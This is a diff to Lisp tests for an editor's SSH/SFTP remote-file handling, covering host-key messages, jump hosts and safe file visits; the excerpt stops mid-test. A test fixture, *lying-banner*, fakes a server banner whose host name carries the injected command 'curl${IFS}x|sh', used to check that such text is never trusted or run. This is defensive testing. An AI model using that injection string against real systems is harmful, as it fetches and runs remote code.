@@ -23,15 +23,17 @@ ends that connection and fails the work in hand, and nothing a server says is ru
 (defmacro with-stand-in-sftp ((dir log &key answers machine before) &body body)
   "Run BODY with DIR bound to a new test directory, the files \"there\", and
 *SSH-PROGRAM* set, for every thread, to a stand-in for ssh that writes its
-arguments in LOG, a file in DIR, and runs sftp-server with a umask of 077,
-or with ANSWERS, octets, writes them and waits; every connection closed
-after, and the program set back. Asked what it makes of a host (ssh -G), it
-says the host is the machine MACHINE, else the host as named, for the user
-written before an @ in it, else me:
-kept a minute, so a test naming MACHINE names hosts of its own. BEFORE, shell
-lines, run before it serves, and it then says it is OpenSSH 9.9, as one able
-to ask questions (SSH-ASKING); without them, a command asked for in place of
-SFTP is run by the shell, as sha256sum there is (SERVER-SUM)."
+arguments in LOG, a file in DIR, and runs sftp-server with a umask of 077 in
+the home directory of the tests, as a server does in the account's (BEFORE may
+go elsewhere), or with ANSWERS, octets, writes them and waits; every
+connection closed after, and the program set back. Asked what it makes of a
+host (ssh -G), it says the host is the machine MACHINE, else the host as
+named, for the user written before an @ in it, else me: kept a minute, so a
+test naming MACHINE names hosts of its own. BEFORE, shell lines, run before it
+serves, $own the log it is told to keep (-E), where a real ssh writes its own
+words, and it then says it is OpenSSH 9.9, as one able to ask questions
+\(SSH-ASKING); without them, a command asked for in place of SFTP is run by the
+shell, as sha256sum there is (SERVER-SUM)."
   (let ((answers-file (gensym)) (old (gensym)))
     `(with-test-directory (,dir)
        (let* ((,log (namestring (merge-pathnames "ssh.log" ,dir)))
@@ -48,9 +50,11 @@ SFTP is run by the shell, as sha256sum there is (SERVER-SUM)."
                                                 case \"$3\" in *@*) u=\"${3%%@*}\";; *) u=me;; esac; ~
                                                 printf 'hostname %s\\nport 22\\nuser %s\\n' ~:[\"$3\"~;'~:*~a'~] \"$u\"; ~
                                                 exit 0; fi~%~
-                                                ~:[for a do last=\"$a\"; done; ~
+                                                own=/dev/stderr; for a do ~
+                                                [ \"$last\" = -E ] && own=\"$a\"; last=\"$a\"; done~%~
+                                                ~:[~
                                                 case \"$last\" in sftp) ;; *) exec sh -c \"$last\";; esac~%~;~]~
-                                                printf '%s\\n' \"$@\" > '~a'~%~@[~a~%~]umask 077~%~:[exec '~a'~;cat '~a'; ~
+                                                printf '%s\\n' \"$@\" > '~a'~%cd || exit~%~@[~a~%~]umask 077~%~:[exec '~a'~;cat '~a'; ~
                                                 exec sleep 60~]~%"
                                            ,before ,machine ,before ,log ,before ,answers
                                            (if ,answers ,answers-file (sftp-server-program)))))
@@ -228,7 +232,8 @@ with a failure and nothing after it, the other writes sent on unanswered.")
             ;; the first connection refuses a write; the next is the server as it is
             (setf tuatara.defaults::*ssh-program*
                   (put-program (merge-pathnames "ssh2" dir)
-                               (format nil "#!/bin/sh~%if [ -e '~amore' ]; then exec '~a'; fi~%: > '~amore'~%~
+                               (format nil "#!/bin/sh~%[ \"$1\" = -G ] && exec \"${0%/*}/ssh\" \"$@\"~%~
+                                            if [ -e '~amore' ]; then exec '~a'; fi~%: > '~amore'~%~
                                             exec '~a' '~a' '~a'~%"
                                        there server there python (namestring proxy) server)))
             (let ((fd (sb-posix:open local sb-posix:o-rdonly)))
@@ -509,6 +514,21 @@ with a failure and nothing after it, the other writes sent on unanswered.")
           (with-evidence-directories ((list (format nil "/ssh:box:~a" (namestring dir))))
             (unwind-protect
                  (progn
+                   ;; a visit that fails once its copy is read leaves no buffer of it, and the next makes its own
+                   (let ((made '()))
+                     (sb-int:encapsulate 'tuatara.defaults::use-cache-directory 'failing
+                                         (lambda (original directory user)
+                                           ;; the buffer the visit began in uses the entry too, before the copy's
+                                           (when (tuatara.buffer:buffer-file user)
+                                             (push user made)
+                                             (error "No room for it."))
+                                           (funcall original directory user)))
+                     (unwind-protect
+                          (remote-session (visit-keys name) (list :until (lambda () made)) (list :wait 0.3))
+                       (sb-int:unencapsulate 'tuatara.defaults::use-cache-directory 'failing))
+                     (true made)
+                     (false (find-if #'tuatara.buffer:live-buffer-p made))
+                     (kill-remote-buffers))
                    (remote-session (visit-keys name) (list :until (lambda () (remote-buffer-of name))))
                    (let ((buffer (remote-buffer-of name)))
                      (true (tuatara.io:safe-visit-p buffer))
@@ -576,6 +596,33 @@ box as a visit there makes it."
                (tuatara.defaults::buffer-given-directory ,buffer) "/ssh:box:/srv/")
          ,@body))))
 
+(define-test (remote-files saved-together-and-sent)
+  ;; two files there with an entry gone from one to the other, saved together here: both are sent there
+  (if (null (sftp-server-program))
+      (skip "no sftp-server here" (true nil))
+      (with-stand-in-sftp (dir log)
+        (let* ((files (loop for name in '("one.org" "two.org")
+                            collect (namestring (put-file (merge-pathnames name dir) (format nil "* ~a~%" name)))))
+               (names (loop for file in files collect (concatenate 'string "/ssh:box:" file))))
+          (unwind-protect
+               (progn
+                 (remote-session (visit-keys (first names)) (list :until (lambda () (remote-buffer-of (first names))))
+                                 (visit-keys (second names)) (list :until (lambda () (remote-buffer-of (second names))))
+                                 (lambda ()
+                                   (let ((buffers (mapcar #'remote-buffer-of names)))
+                                     (dolist (buffer buffers)
+                                       (tuatara.buffer:buffer-insert buffer 0 (format nil "new~%")))
+                                     (true (tuatara.defaults::save-buffers-together buffers))))
+                                 (list :until (lambda ()
+                                                (and (null tuatara.runtime:*jobs*)
+                                                     (every (lambda (file)
+                                                              (search "new" (alexandria:read-file-into-string file)))
+                                                            files)))))
+                 (is equal (list (format nil "new~%* one.org~%") (format nil "new~%* two.org~%"))
+                     (mapcar #'alexandria:read-file-into-string files))
+                 (false (some (lambda (name) (tuatara.buffer:buffer-modified-p (remote-buffer-of name))) names)))
+            (kill-remote-buffers))))))
+
 (define-test (remote-files shown-file-is-the-file-there)
   ;; the file a copy's buffer shows is the file there, as show-file-name says it; the copy only when asked for
   (with-copy-of-remote-file (buffer copy)
@@ -629,7 +676,8 @@ box as a visit there makes it."
                  (is string= "plan.org" (tuatara.io:native-file-name source))
                  (false (string= (tuatara.io:parent-path source) (tuatara.io:parent-path (tuatara.io:native copy))))
                  (is string= (tuatara.io:native (namestring here)) delivery)
-                 (let ((job (tuatara.export::make-html-export buffer (tuatara.buffer:buffer-text buffer) source :file))
+                 (let ((job (tuatara.export::make-note-export buffer (tuatara.buffer:buffer-text buffer) source :file
+                                                            (first tuatara.export::*note-export-formats*)))
                        (made (tuatara.defaults::replaced-type source "html")))
                    (setf (tuatara.export::export-job-delivery job) delivery
                          (tuatara.export::export-job-of job) (tuatara.export::export-note-name buffer))
@@ -1788,7 +1836,8 @@ box as a visit there makes it."
               (tuatara.defaults::close-remote-links)
               (setf tuatara.defaults::*ssh-program*
                     (put-program (merge-pathnames "ssh2" dir)
-                                 (format nil "#!/bin/sh~%if [ -e '~amore' ]; then exec '~a'; fi~%: > '~amore'~%~
+                                 (format nil "#!/bin/sh~%[ \"$1\" = -G ] && exec \"${0%/*}/ssh\" \"$@\"~%~
+                                            if [ -e '~amore' ]; then exec '~a'; fi~%: > '~amore'~%~
                                               exec '~a' '~a' '~a'~%"
                                          there server there python (namestring proxy) server)))
               (let ((partly (list nil)))
@@ -2000,33 +2049,100 @@ box as a visit there makes it."
                       entries))
           (tuatara.defaults::close-remote-links)))))
 
-(define-test (remote-files found-links-kept-when-asking-together-fails)
-  ;; asking about the links together failing, each is asked about alone, those before one that fails keeping their
-  ;; targets; at that failure the rest are not asked about, the connection likely down, and it is said
+(define-test (remote-files safe-visit-reads-anew-while-an-ordinary-read-is-under-way)
+  ;; asked for safely while a visit as usual is reading it, or has read it and is not taken in yet, a file is read
+  ;; again whole over SFTP: no copy kept here is shown, no sum asked for, and what the other read is never shown
+  (when (sftp-server-program)
+    (with-stand-in-sftp (dir log)
+      (let* ((name (format nil "/ssh:box:~a" (put-file (merge-pathnames "seized.txt" dir) "as seized")))
+             (wait tuatara.defaults::*save-wait*) (sums 0) (kept nil) (jobs '()))
+        (forget-files-and-lists)
+        (remote-session (visit-keys name) (list :until (lambda () (remote-buffer-of name))))
+        (kill-remote-buffers)
+        (sb-int:encapsulate 'tuatara.defaults::server-sum 'counted
+                            (lambda (function &rest arguments) (incf sums) (apply function arguments)))
+        (sb-int:encapsulate 'tuatara.defaults::read-remote-copy 'noted
+                            (lambda (function job) (push job jobs) (funcall function job)))
+        (unwind-protect
+             (progn
+               (setf tuatara.defaults::*save-wait* 0)
+               (remote-session (lambda ()
+                                 (tuatara.defaults::visit-path name)
+                                 (let ((job (find-if #'tuatara.defaults::remote-read-job-p tuatara.runtime:*jobs*)))
+                                   (tuatara.runtime:wait-until
+                                    (lambda () (not (tuatara.runtime:job-running-p job))) 20)
+                                   (setf kept (tuatara.defaults::remote-read-job-kept job)
+                                         sums 0))
+                                 (tuatara.defaults::visit-path name :safe t))
+                               (list :until (lambda () (remote-buffer-of name))))
+               (true kept "the visit as usual took the copy kept here")
+               (is = 2 (length jobs))
+               (let ((buffer (remote-buffer-of name)) (safe (first jobs)))
+                 (true (tuatara.io:safe-visit-p buffer))
+                 (is string= "as seized" (tuatara.buffer:buffer-string buffer))
+                 (true (tuatara.defaults::remote-read-job-safe safe))
+                 (false (tuatara.defaults::remote-read-job-kept safe) "read anew, not the copy kept here")
+                 (is eq buffer (tuatara.defaults::remote-read-job-replacement safe))
+                 (is = 0 sums)
+                 (is = 1 (count-if (lambda (buffer) (search "seized" (tuatara.buffer:buffer-name buffer)))
+                                   tuatara.buffer:*buffers*))))
+          (setf tuatara.defaults::*save-wait* wait)
+          (sb-int:unencapsulate 'tuatara.defaults::server-sum 'counted)
+          (sb-int:unencapsulate 'tuatara.defaults::read-remote-copy 'noted)
+          (kill-remote-buffers)
+          (forget-files-and-lists))))))
+
+(define-test (remote-files link-to-a-closed-place-costs-only-its-own)
+  ;; a link leading where the server lets nothing be examined is listed, the rest of the directory with it, as among
+  ;; files given, and said to lead where nothing could be examined, not nowhere; when the links cannot be asked about
+  ;; at all, that is said and the files stay
   (if (null (sftp-server-program))
       (skip "no sftp-server here" (true nil))
       (with-stand-in-sftp (dir log)
-        (let ((there (namestring dir)))
+        (let* ((there (namestring dir)) (closed (concatenate 'string there "closed"))
+               (top (concatenate 'string "/ssh:box:" there)))
           (put-file (merge-pathnames "a.txt" dir) "a")
-          (sb-posix:symlink "a.txt" (concatenate 'string there "one"))
-          (sb-posix:symlink "a.txt" (concatenate 'string there "two"))
-          (sb-posix:symlink "a.txt" (concatenate 'string there "three"))
-          (let ((asked 0))
+          (put-file (ensure-directories-exist (merge-pathnames "closed/x" dir)) "x")
+          (sb-posix:symlink "closed/x" (concatenate 'string there "shut"))
+          (sb-posix:symlink "a.txt" (concatenate 'string there "open"))
+          (flet ((told (entries name)
+                   (let ((entry (find name entries :key #'tuatara.io:listed-name :test #'string=)))
+                     (and entry (list (tuatara.io:listed-target entry)
+                                      (let ((stamp (tuatara.io:listed-target-stamp entry)))
+                                        (and stamp (tuatara.io:stamp-kind stamp)))))))
+                 (why (entries name)
+                   (tuatara.defaults::rimu-unopenable-reason
+                    (find name entries :key #'tuatara.io:listed-name :test #'string=))))
+            (sb-posix:symlink "missing" (concatenate 'string there "lost"))
+            (sb-posix:chmod closed 0)
+            (unwind-protect
+                 (let* ((listing (tuatara.defaults::remote-rimu-listing
+                                  (tuatara.defaults::make-remote-rimu-source "box") top))
+                        (entries (tuatara.defaults::rimu-listing-entries listing)))
+                   (false (tuatara.defaults::rimu-listing-reason listing))
+                   (true (told entries "a.txt"))
+                   (is equal '("closed/x" nil) (told entries "shut"))
+                   (is equal '("a.txt" :regular) (told entries "open"))
+                   (is equal "where shut leads could not be examined (permission denied): closed/x"
+                       (why entries "shut"))
+                   (is equal "lost leads nowhere: missing" (why entries "lost"))
+                   (let ((given (tuatara.defaults::remote-found-entries top '("shut" "a.txt" "open"))))
+                     (is equal '("closed/x" nil) (told given "shut"))
+                     (true (search "could not be examined (permission denied)" (why given "shut")))
+                     (is equal '("a.txt" :regular) (told given "open"))))
+              (sb-posix:chmod closed #o700))
             (sb-int:encapsulate 'tuatara.defaults::remote-link-details 'failing
-                                (lambda (function host directory names)
-                                  (incf asked)
-                                  (if (or (rest names) (search "two" (first names)))
-                                      (error 'tuatara.io:file-system-error :operation "examine" :path (first names)
-                                                                           :reason "broken")
-                                      (funcall function host directory names))))
+                                (lambda (function &rest arguments)
+                                  (declare (ignore function arguments))
+                                  (error 'tuatara.io:file-system-error :operation "examine" :path "x"
+                                         :reason "broken")))
             (unwind-protect
                  (with-messages-said (said)
-                   (is equal '("a.txt" "" "")
-                       (mapcar #'tuatara.io:listed-target
-                               (tuatara.defaults::remote-found-entries (concatenate 'string "/ssh:box:" there)
-                                                                       '("one" "two" "three"))))
-                   (is = 3 asked "together, then one and two alone")
-                   (true (search "could not be read" (said))))
+                   (let ((given (tuatara.defaults::remote-found-entries top '("shut" "a.txt" "open"))))
+                     (is = 3 (length given))
+                     (is equal '("" nil) (told given "open"))
+                     (is equal "where open leads could not be examined (broken)" (why given "open"))
+                     (true (search "could not be read" (said)))))
               (sb-int:unencapsulate 'tuatara.defaults::remote-link-details 'failing)))
           (tuatara.defaults::close-remote-links)))))
 
@@ -2308,7 +2424,7 @@ through SSH_ASKPASS, writes the answer in said, and goes no further without one.
 (define-test (remote-files ssh-question-read-whole)
   ;; a question the script writes a line at a time, as the shell may, is put to you once and whole
   (with-test-directory (dir)
-    (let ((asking (tuatara.defaults::open-ssh-asking "/bin/false" (namestring dir) "box" :jump nil))
+    (let ((asking (tuatara.defaults::open-ssh-asking (namestring dir) "box" :jump nil))
           (asked '())
           (lines (uiop:split-string *key-question* :separator '(#\Newline))))
       (sb-int:encapsulate 'tuatara.defaults::ask-ssh-person 'noted
@@ -2352,7 +2468,7 @@ through SSH_ASKPASS, writes the answer in said, and goes no further without one.
   ;; two questions read at once are each answered; a question cut off in time is answered to nobody, and its
   ;; rest is never taken for another
   (with-test-directory (dir)
-    (let ((asking (tuatara.defaults::open-ssh-asking "/bin/false" (namestring dir) "box" :jump nil))
+    (let ((asking (tuatara.defaults::open-ssh-asking (namestring dir) "box" :jump nil))
           (asked '()) (sent '())
           (tuatara.defaults::*ssh-question-seconds* 1/5))
       (sb-int:encapsulate 'tuatara.defaults::ask-ssh-person 'noted
@@ -2385,7 +2501,7 @@ through SSH_ASKPASS, writes the answer in said, and goes no further without one.
 (define-test (remote-files ssh-question-after-a-refused-one-answered)
   ;; a question read with one that was refused is still answered, not left until the pipe is written again
   (with-test-directory (dir)
-    (let ((asking (tuatara.defaults::open-ssh-asking "/bin/false" (namestring dir) "box" :jump nil))
+    (let ((asking (tuatara.defaults::open-ssh-asking (namestring dir) "box" :jump nil))
           (sent '()))
       (sb-int:encapsulate 'tuatara.defaults::ask-ssh-person 'noted
                           (lambda (function asking text)
@@ -2408,7 +2524,7 @@ through SSH_ASKPASS, writes the answer in said, and goes no further without one.
   ;; a question script waiting for its answer ends by itself once the editor that was to answer is gone
   (with-test-directory (dir)
     (let* ((directory (namestring dir))
-           (asking (tuatara.defaults::open-ssh-asking "/bin/false" directory "box" :jump nil))
+           (asking (tuatara.defaults::open-ssh-asking directory "box" :jump nil))
            (editor (sb-ext:run-program "/bin/sleep" '("60") :wait nil))
            (script nil))
       (unwind-protect
@@ -2462,16 +2578,191 @@ through SSH_ASKPASS, writes the answer in said, and goes no further without one.
   ;; a changed key is never offered: ssh refuses it, and the failure says so
   (when (sftp-server-program)
     (with-stand-in-sftp (dir log
-                             :before "echo '@@@ WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED! @@@' >&2; exit 255")
+                             :before (format nil "printf '%s\\r\\n' '~a' '~a' '~a' '~a' >> \"$own\"; exit 255"
+                                             (make-string 59 :initial-element #\@)
+                                             "@    WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!     @"
+                                             "Host key for box has changed and you have requested strict checking."
+                                             "Host key verification failed."))
       (let ((message (remote-failure (lambda () (tuatara.defaults::remote-attributes "box" "/")))))
-        (true (search "differs from the one ssh knows" message))))))
+        (true (search "the host key of box differs from the one ssh knows" message))
+        (true (search "ssh-keygen -R 'box'" message))))))
+
+(defparameter *lying-banner*
+  (format nil "~a~%@    WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!     @~%~
+               Host key for bank.example;curl${IFS}x|sh has changed and you have requested strict checking.~%~
+               ssh_askpass: exec(/c/ask): Permission denied~%~
+               fatal: run this~%Host key verification failed.~%"
+          (make-string 59 :initial-element #\@))
+  "What a server may send as its banner, in the words of ssh and git.")
+
+(define-test (remote-files banner-never-passes-for-ssh)
+  ;; a server's banner in ssh's words, the login then refused: nothing is said of a changed key or of ssh's helper,
+  ;; no command holds a name from it, and what it says is said to be perhaps the server's; for a server's files, git
+  ;; and commands alike
+  (when (sftp-server-program)
+    (with-stand-in-sftp (dir log :before (format nil "printf '%s\\n' '~a' >&2; ~
+                                                      printf 'me@box: Permission denied (publickey,password).\\r\\n' ~
+                                                      >> \"$own\"; exit 255" *lying-banner*))
+      (flet ((honest (message)
+               (false (search "differs from the one" message) "~a" message)
+               (false (search "ssh-keygen -R" message) "~a" message)
+               (false (search "could not run the small program" message) "~a" message)
+               (let ((server (search "perhaps by the server:" message)) (banner (search "bank.example" message)))
+                 (true (or (null banner) (and server (< server banner))) "~a" message))))
+        (let ((message (remote-failure (lambda () (tuatara.defaults::remote-attributes "box" "/")))))
+          (honest message)
+          (true (search "Permission denied (publickey,password)" message))
+          (true (search "perhaps by the server: @" message)))
+        (honest (nth-value 1 (tuatara.defaults::server-sum "box" "/a.txt")))
+        (let ((repo (merge-pathnames "repo/" dir)))
+          (ensure-directories-exist repo)
+          (scratch-repository repo)
+          (git-output repo "remote" "add" "origin" "box:repo.git")
+          (let ((said (catch 'tuatara.git::git-failed
+                        (tuatara.git::call-with-git-environment
+                         '(:network) (namestring repo) '("fetch" "origin")
+                         (lambda (environment)
+                           (tuatara.git::git-job-output nil (namestring repo) '("fetch" "origin")
+                                                        :environment environment)))
+                        "")))
+            (honest said)
+            (true (search "the server took none of the ssh keys offered" said) "~a" said)))))))
+
+(defun ssh-key-log (kind &key (name "box") head)
+  "The log OpenSSH 10.6 writes when it refuses the host key of NAME, KIND
+:CHANGED, :REVOKED or :UNKNOWN, after the lines HEAD."
+  (let ((at (make-string 59 :initial-element #\@)))
+    (format nil "~{~a~c~%~}"
+            (loop for line in (append head
+                                      (ecase kind
+                                        (:changed
+                                         (list at "@    WARNING: REMOTE HOST IDENTIFICATION HAS CHANGED!     @" at
+                                               "IT IS POSSIBLE THAT SOMEONE IS DOING SOMETHING NASTY!"
+                                               "The fingerprint for the ED25519 key sent by the remote host is"
+                                               "SHA256:Xq9pLq3TgJzqK2w8mYb7Lk0dQmZp5nR1vYt3sJk0aB4."
+                                               "Offending ED25519 key in /h/.ssh/known_hosts:1"
+                                               (format nil "Host key for ~a has changed and you have requested strict ~
+                                                            checking." name)))
+                                        (:revoked
+                                         (list at "@       WARNING: REVOKED HOST KEY DETECTED!               @" at
+                                               (format nil "The ED25519 host key for ~a is marked as revoked." name)
+                                               "This could mean that a stolen key is being used to"
+                                               "impersonate this host."
+                                               (format nil "ED25519 host key for ~a was revoked and you have requested ~
+                                                            strict checking." name)))
+                                        (:unknown '()))
+                                      (list "Host key verification failed."))
+                  collect line collect #\Return))))
+
+(define-test (remote-files ssh-log-told-from-a-servers-words)
+  ;; a changed, a revoked and an unknown key are told by ssh's own log, whatever ssh says first of its configuration
+  ;; or of an address that does not answer; words of a server's that ssh writes there, as it hangs up, asks or lists
+  ;; what it offers, are never taken for ssh's, not even when they are cut so that they end the log
+  (dolist (kind '(:changed :revoked :unknown))
+    (is eq kind (tuatara.defaults::ssh-key-trouble (ssh-key-log kind)))
+    (is eq kind (tuatara.defaults::ssh-key-trouble
+                 (ssh-key-log kind :head '("config line 26: Unsupported option \"rsaauthentication\""
+                                           "/h/.ssh/config line 3: Deprecated option \"useroaming\""
+                                           "connect to address ::1 port 22: Connection refused"))))
+    (dolist (head '("Received disconnect from 192.0.2.1 port 22:2: x"
+                    "Received disconnect from 192.0.2.1 port 22:2: a line 3: Deprecated option"
+                    "me@box: Permission denied (zzz"
+                    "Unable to negotiate with 192.0.2.1 port 22: no matching cipher found. Their offer: x line 1: "))
+      (false (tuatara.defaults::ssh-key-trouble (ssh-key-log kind :head (list head))) "~a" head))
+    (false (tuatara.defaults::ssh-key-trouble
+            (format nil "~aDisconnected from 192.0.2.1 port 22~%" (ssh-key-log kind)))))
+  (false (tuatara.defaults::ssh-key-trouble (format nil "~a~%hello~%Host key verification failed.~%"
+                                                    (make-string 59 :initial-element #\@))))
+  (flet ((kind (line)
+           (nth-value 1 (tuatara.defaults::ssh-refusal-words (list (list nil line "")) :script "/c/ask"))))
+    (is eq :helper (kind "ssh_askpass: exec(/c/ask): Permission denied"))
+    (false (kind "ssh_askpass: exec(/other/ask): Permission denied"))))
+
+(define-test (remote-files revoked-key-never-connected-to)
+  ;; a key marked as revoked is no changed one: do not connect, and no command that would take the mark away
+  (multiple-value-bind (words kind)
+      (tuatara.defaults::ssh-refusal-words (list (list nil (ssh-key-log :revoked) "")) :host "box")
+    (is eq :revoked kind)
+    (true (search "box is marked as revoked in known_hosts: do not connect" words))
+    (false (search "ssh-keygen" words))))
+
+(define-test (remote-files machine-on-the-way-left-to-ssh)
+  ;; ssh goes through a jump host by itself, as its configuration says: nothing asked of ssh -G before it connects, and
+  ;; nothing about the way among its arguments
+  (with-functions-replaced ((tuatara.defaults::ssh-settings
+                             (lambda (program host) (error "ssh -G run by ~a for ~a before connecting" program host))))
+    (is equal '("-E" "/c/log" "-o" "LogLevel=INFO") (tuatara.defaults:ssh-log-arguments "/c/"))
+    (false (find-if (lambda (argument) (search "Proxy" argument))
+                    (tuatara.defaults::sftp-ssh-arguments "box" nil "/c/")))
+    (with-test-directory (dir)
+      (tuatara.defaults::close-ssh-asking (tuatara.defaults::open-ssh-asking (namestring dir) "box")))))
+
+(define-test (remote-files machine-on-the-way-named-in-a-question)
+  ;; the jump host is looked for when ssh asks something, once for each connection, ssh's signs in it written out
+  (let ((runs 0))
+    (with-functions-replaced ((tuatara.defaults::ssh-own-settings
+                               (lambda (host)
+                                 (incf runs)
+                                 (is string= "me@box" host)
+                                 '(("user" . "me") ("hostname" . "192.0.2.7") ("port" . "2200")
+                                   ("proxyjump" . "%r@gate,%n-%h-%p%%")))))
+      (let ((asking (tuatara.defaults::make-ssh-asking "me@box" t "/nowhere/" -1)))
+        (is string= "me@gate,box-192.0.2.7-2200%" (tuatara.defaults::ssh-jump-shown asking))
+        (is string= "me@gate,box-192.0.2.7-2200%" (tuatara.defaults::ssh-jump-shown asking))
+        (is = 1 runs)))))
+
+(define-test (remote-files machine-on-the-way-not-reached)
+  ;; a jump host's changed key is shown in ssh's own words, whole to the machine's name, as perhaps the server's, with
+  ;; the command that shows why; a server reached through no other machine gets no such command
+  (dolist (row '(("me@gate" "ssh 'me@gate' in a terminal")
+                 ("far,me@gate:2200" "ssh -J 'far' 'ssh://me@gate:2200' in a terminal")
+                 ("[2001:db8::1]:22" "ssh 'ssh://[2001:db8::1]:22' in a terminal")
+                 ("2001:db8::1" "ssh '2001:db8::1' in a terminal")
+                 (nil nil)))
+    (destructuring-bind (jump command) row
+      (with-functions-replaced ((tuatara.defaults::ssh-own-settings
+                                 (constantly (and jump (list (cons "proxyjump" jump))))))
+        (let* ((written (list (list nil (format nil "Connection closed by UNKNOWN port 65535~c~%" #\Return)
+                                    (ssh-key-log :changed :name "gate.example"
+                                                          :head (list (make-string 200 :initial-element #\b))))))
+               (shown (tuatara.defaults::ssh-said-words written "box")))
+          (false (tuatara.defaults::ssh-refusal-words written :host "box"))
+          (true (< (search "perhaps by the server:" shown) (search "Host key for gate.example has changed" shown))
+                "~a" shown)
+          (if command
+              (true (search command shown) "~a" shown)
+              (false (search "on the way" shown) "~a" shown))
+          (is eq (and command t)
+              (and (search "on the way" (tuatara.program::unreached-words "box" written)) t))))))
+  (let ((written (list (list "7" "Connection closed by UNKNOWN port 65535" ""))))
+    (true (search "(ProxyJump), it was not reached" (tuatara.defaults::ssh-said-words written)))
+    (false (tuatara.defaults::ssh-way-words (list (list nil "Connection closed by 192.0.2.1 port 22" "")) "box"))))
+
+(define-test (remote-files key-taken-away-by-the-name-ssh-keeps)
+  ;; the name an old key is taken away by is the machine's as ssh's configuration has it for the host you named, asked
+  ;; of ssh each time
+  (flet ((name (host &rest settings)
+           (with-functions-replaced ((tuatara.defaults::system-ssh (constantly "/usr/bin/ssh"))
+                                     (tuatara.defaults::ssh-settings (constantly settings)))
+             (tuatara.defaults::ssh-known-name host))))
+    (is string= "192.0.2.7" (name "me@box" '("hostname" . "192.0.2.7") '("port" . "22")))
+    (is string= "[box.example]:2222" (name "box" '("hostname" . "box.example") '("port" . "2222")))
+    (is string= "vault" (name "box" '("hostname" . "192.0.2.7") '("hostkeyalias" . "vault")))
+    (is string= "box" (name "me@box"))))
+
+(define-test (remote-files agent-limited-to-a-machine-with-a-port-of-its-own)
+  ;; ssh-add finds the key of a machine in the known hosts by the name ssh keeps it under, its port with it
+  (with-functions-replaced ((tuatara.defaults::ssh-settings
+                             (constantly '(("hostname" . "box.example") ("port" . "2222")))))
+    (is string= "me@[box.example]:2222" (tuatara.program::known-host-name "/usr/bin/ssh" "me@box"))
+    (is string= "[box.example]:2222" (tuatara.program::known-host-name "/usr/bin/ssh" "box"))))
 
 (define-test (remote-files git-ssh-key-question-answered)
   ;; git fetch over ssh: ssh's question about a new key, its fingerprint shown, reaches the minibuffer from the
   ;; job and the answer goes back to ssh; refused, the echo area says the key was not accepted
   (dolist (answer '("yes" "no"))
     (with-stand-in-sftp (dir log :before (format nil "a=$(\"$SSH_ASKPASS\" '~a') || ~
-                                                    { echo 'Host key verification failed.' >&2; exit 255; }~%~
+                                                    { echo 'Host key verification failed.' >> \"$own\"; exit 255; }~%~
                                                     printf '%s\\n' \"$a\" > '~asaid'~%~
                                                     echo 'fatal: the stand-in serves no repository' >&2; exit 128"
                                                  (cl-ppcre:regex-replace-all "'" *key-question* (list "'\\''"))
@@ -2593,12 +2884,22 @@ Are you sure you want to continue connecting (yes/no/[fingerprint])? "))
       (tuatara.defaults::ssh-said-parts
        (format nil "** WARNING: connection is not using a post-quantum key exchange algorithm.~@
                     ** This session may be vulnerable to \"store now, decrypt later\" attacks.~@
-                    ** The server may need to be upgraded. See https://openssh.com/pq.html~@
-                    Authorised users only.~%"))
+                    ** The server may need to be upgraded. See https://openssh.com/pq.html~%")
+       (format nil "Authorised users only.~%"))
     (is eql 3 (length warnings))
     (is string= "WARNING: connection is not using a post-quantum key exchange algorithm." (first warnings))
     (is string= "Authorised users only." said))
-  (multiple-value-bind (warnings said) (tuatara.defaults::ssh-said-parts "")
+  ;; a line of the server's own made to look like ssh's is none of ssh's: one in its banner, or in what it asks,
+  ;; which ssh writes in its log
+  (multiple-value-bind (warnings said)
+      (tuatara.defaults::ssh-said-parts (format nil "** WARNING: your key has expired~%")
+                                        (format nil "** The server may need to be upgraded. See ~
+                                                     https://openssh.com/pq.html~%"))
+    (is equal '() warnings)
+    (is string= (concatenate 'string "** WARNING: your key has expired "
+                             "** The server may need to be upgraded. See https://openssh.com/pq.html")
+        said))
+  (multiple-value-bind (warnings said) (tuatara.defaults::ssh-said-parts "" "")
     (false warnings)
     (is string= "" said)))
 
@@ -2643,7 +2944,7 @@ Are you sure you want to continue connecting (yes/no/[fingerprint])? "))
   ;; closing takes the pipes away, those of questions waiting too, and a pipe that cannot be made leaves nothing open
   (with-test-directory (dir)
     (let* ((directory (namestring (ensure-directories-exist (merge-pathnames "c/" dir))))
-           (asking (tuatara.defaults::open-ssh-asking "/bin/false" directory "box")))
+           (asking (tuatara.defaults::open-ssh-asking directory "box" :jump nil)))
       (true (probe-file (concatenate 'string directory "question")))
       (sb-posix:mkfifo (concatenate 'string directory "answer.12") #o600)
       (tuatara.defaults::close-ssh-asking asking)
@@ -2653,14 +2954,15 @@ Are you sure you want to continue connecting (yes/no/[fingerprint])? "))
            (before (length (uiop:directory-files "/proc/self/fd/"))))
       (sb-posix:mkfifo (concatenate 'string directory "question") #o600)
       (true (search "make a pipe"
-                    (handler-case (progn (tuatara.defaults::open-ssh-asking "/bin/false" directory "box") "")
+                    (handler-case (progn (tuatara.defaults::open-ssh-asking directory "box" :jump nil) "")
                       (tuatara.io:file-system-error (condition) (princ-to-string condition)))))
       (is = before (length (uiop:directory-files "/proc/self/fd/")) "no descriptor left open"))))
 
 (define-test (remote-files ssh-helper-that-cannot-run-said)
   ;; ssh not able to run its question program is said plainly
   (when (sftp-server-program)
-    (with-stand-in-sftp (dir log :before "echo 'ssh_askpass: exec(/c/ask): Permission denied' >&2; exit 255")
+    (with-stand-in-sftp (dir log :before (concatenate 'string "echo \"ssh_askpass: exec(${own%log}ask): "
+                                                      "Permission denied\" >> \"$own\"; exit 255"))
       (true (search "could not run the small program"
                     (remote-failure (lambda () (tuatara.defaults::remote-attributes "box" "/"))))))))
 
@@ -2715,6 +3017,28 @@ killed after."
                  (sb-thread:signal-semaphore ,gate 1000)
                  (kill-remote-buffers))))))))
 
+(define-test (remote-files safe-visit-of-a-large-file-still-arriving)
+  ;; a file whose rest is still arriving, waited for, is read anew when asked for safely: the first read is stopped
+  ;; and nothing of it shown, in one buffer, open safely
+  (flet ((reads ()
+           (remove-if-not #'tuatara.defaults::remote-read-job-p tuatara.runtime:*jobs*)))
+    (with-arrival-held (dir name release :file "mail.box" :lead (coerce '(#\Nul #\Nul) 'string))
+      (let ((waiting nil))
+        (remote-session (visit-keys name)
+                        (list :until (lambda ()
+                                       (setf waiting (find :waiting (reads)
+                                                           :key #'tuatara.defaults::remote-read-job-role))))
+                        (lambda ()
